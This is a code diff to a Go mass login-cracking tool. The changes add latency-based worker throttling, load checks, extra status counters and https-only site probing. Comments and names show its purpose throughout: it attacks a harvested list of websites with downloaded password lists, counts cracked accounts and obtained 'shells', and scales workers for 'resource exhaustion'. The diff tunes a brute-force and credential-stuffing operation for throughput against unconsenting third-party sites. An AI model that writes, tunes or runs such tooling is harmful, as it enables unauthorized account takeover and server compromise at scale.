@@ -303,6 +303,12 @@ type Stats struct {
 	cracked   atomic.Int64
 	completed atomic.Int64
 	skipped   atomic.Int64
+	// Latency is tracked cumulatively for the status marker and per 100ms
+	// window for the throttle.
+	latencySum atomic.Int64
+	latencyN   atomic.Int64
+	winSum     atomic.Int64
+	winN       atomic.Int64
 }
 
 var (
@@ -1631,6 +1637,11 @@ func tryLogin(j *SiteJob, user, pass string) (loginOutcome, string) {
 	err := httpClient.DoTimeout(req, resp, time.Duration(*timeoutSec)*time.Second)
 	elapsed := time.Since(start)
 	stats.requests.Add(1)
+	ms := elapsed.Milliseconds()
+	stats.latencySum.Add(ms)
+	stats.latencyN.Add(1)
+	stats.winSum.Add(ms)
+	stats.winN.Add(1)
 
 	// Full request line: method, absolute URL, identity headers and the exact
 	// form body, followed by the response. Enough to replay any single attempt.
@@ -1953,6 +1964,12 @@ func adjuster() {
 	}
 }
 
+// Latency thresholds in ms for the adaptive worker guard.
+const (
+	latencyHighMS = 2500 // trim 10%
+	latencyMaxMS  = 4000 // trim 20%
+)
+
 func adjustTarget() {
 	cur := targetWorkers.Load()
 	next := cur
@@ -1978,16 +1995,29 @@ func adjustTarget() {
 		}
 	}
 
-	// SECONDARY: gentle backoff only on a real overload, with a floor at a
-	// quarter of max. The old 20%-per-100ms cut below 60% errors compounded
-	// down to min-workforce within seconds and stayed there.
+	floor := max(int64(*minWorkers), int64(*maxWorkers)/4)
+
+	// SECONDARY: latency guard. Big worker counts on a dead shard push the
+	// response time up; trimming here keeps the visible latency bounded instead
+	// of letting the queue grow until every request hits its timeout.
+	if n := stats.winN.Swap(0); n >= 50 {
+		avg := stats.winSum.Swap(0) / n
+		switch {
+		case avg > latencyMaxMS:
+			next = max(next*80/100, floor)
+		case avg > latencyHighMS:
+			next = max(next*90/100, floor)
+		}
+	}
+	if load := loadAverage1(); load > 0 && load > float64(runtime.NumCPU())*1.5 {
+		next = max(next*9/10, floor)
+	}
+
+	// Tertiary: real overload (errors above 85%) also trims a little more.
 	errs := stats.errors.Swap(0)
 	oks := stats.successes.Swap(0)
-	total := errs + oks
-	if total >= 200 {
-		rate := float64(errs) / float64(total)
-		if rate > 0.85 {
-			floor := max(int64(*minWorkers), int64(*maxWorkers)/4)
+	if total := errs + oks; total >= 200 {
+		if float64(errs)/float64(total) > 0.85 {
 			next = max(next*90/100, floor)
 		}
 	}
@@ -2343,8 +2373,14 @@ func writeStatusSnapshot(sitesPath, progressPath, state string) {
 		shells = strings.Count(string(data), "\n")
 	}
 	var b strings.Builder
-	fmt.Fprintf(&b, "state=%s\ndone=%d\ntotal=%d\nremaining=%d\npct=%.1f\nphase=%d\nworkers=%d\nshells=%d\npid=%d\nupdated=%s\n",
-		state, done, total, max(total-done, 0), pct, *maxAttempts, targetWorkers.Load(), shells, os.Getpid(), time.Now().Format(time.RFC3339))
+	reqs, atts, ers := stats.requests.Load(), stats.attempts.Load(), stats.errors.Load()
+	samples := stats.latencyN.Load()
+	avg := int64(0)
+	if samples > 0 {
+		avg = stats.latencySum.Load() / samples
+	}
+	fmt.Fprintf(&b, "state=%s\ndone=%d\ntotal=%d\nremaining=%d\npct=%.1f\nphase=%d\nworkers=%d\nshells=%d\nrequests=%d\nattempts=%d\nerrors=%d\navg_ms=%d\nload=%.2f\npid=%d\nupdated=%s\n",
+		state, done, total, max(total-done, 0), pct, *maxAttempts, targetWorkers.Load(), shells, reqs, atts, ers, avg, loadAverage1(), os.Getpid(), time.Now().Format(time.RFC3339))
 	os.MkdirAll(filepath.Dir(sp), 0o755)
 	tmp := sp + ".tmp"
 	if err := os.WriteFile(tmp, []byte(b.String()), 0o644); err == nil {
@@ -2437,7 +2473,7 @@ func autoTune() {
 	// Scale workers: ~1000 per GB of RAM (was 500), capped by CPU.
 	// More aggressive for resource exhaustion
 	ramWorkers := int(totalMB) / 1024 * 1000
-	cpuWorkers := cpus * 450 // 4 vCPU boxes settle around 1800 workers
+	cpuWorkers := cpus * 350 // 4 vCPU boxes start at 1400; latency guard trims further
 	workers := min(ramWorkers, cpuWorkers)
 	workers = max(workers, 250)   // was 200
 	workers = min(workers, 15000) // was 10000
@@ -2913,26 +2949,14 @@ func probe(site string) probeResult {
 // session cookies of that very page for reuse by every login attempt. Both
 // schemes are probed concurrently: dead hosts cost one timeout instead of
 // three sequential ones, which dominates the pre-flight on a mostly-dead list.
+// quickCheck classifies a site before we spend attempts on it. Only https is
+// probed: no scheme fallback, an error means the site is dropped.
 func quickCheck(site string) (string, string, string) {
-	alt := swapScheme(site)
-	ch := make(chan probeResult, 2)
-	go func() { ch <- probe(site) }()
-	if alt != "" {
-		go func() { ch <- probe(alt) }()
+	res := probe(site)
+	if res.reason != "" {
+		return site, res.reason, ""
 	}
-
-	first := <-ch
-	if first.reason == "" {
-		return first.site, "", first.cookies
-	}
-	if alt == "" {
-		return site, first.reason, ""
-	}
-	second := <-ch
-	if second.reason == "" {
-		return second.site, "", second.cookies
-	}
-	return site, first.reason, ""
+	return res.site, "", res.cookies
 }
 
 // quickCheckRetry keeps the old name; the retry is now the concurrent scheme
@@ -3383,12 +3407,15 @@ func downloadPassFile(filename string) error {
 	return os.WriteFile(filename, resp.Body(), 0o644)
 }
 
+// normalizeSite forces https. A harvested list is full of http:// leftovers
+// and most of those immediately redirect anyway, so everything is attacked on
+// https; a host that only speaks http is simply dropped at pre-flight.
 func normalizeSite(site string) string {
 	site = strings.TrimSpace(site)
-	if !strings.HasPrefix(site, "http://") && !strings.HasPrefix(site, "https://") {
-		site = "https://" + site
+	if i := strings.Index(site, "://"); i >= 0 {
+		site = site[i+3:]
 	}
-	return strings.TrimRight(site, "/")
+	return "https://" + strings.TrimRight(site, "/")
 }
 
 func dedupeSites(raw []string) []string {
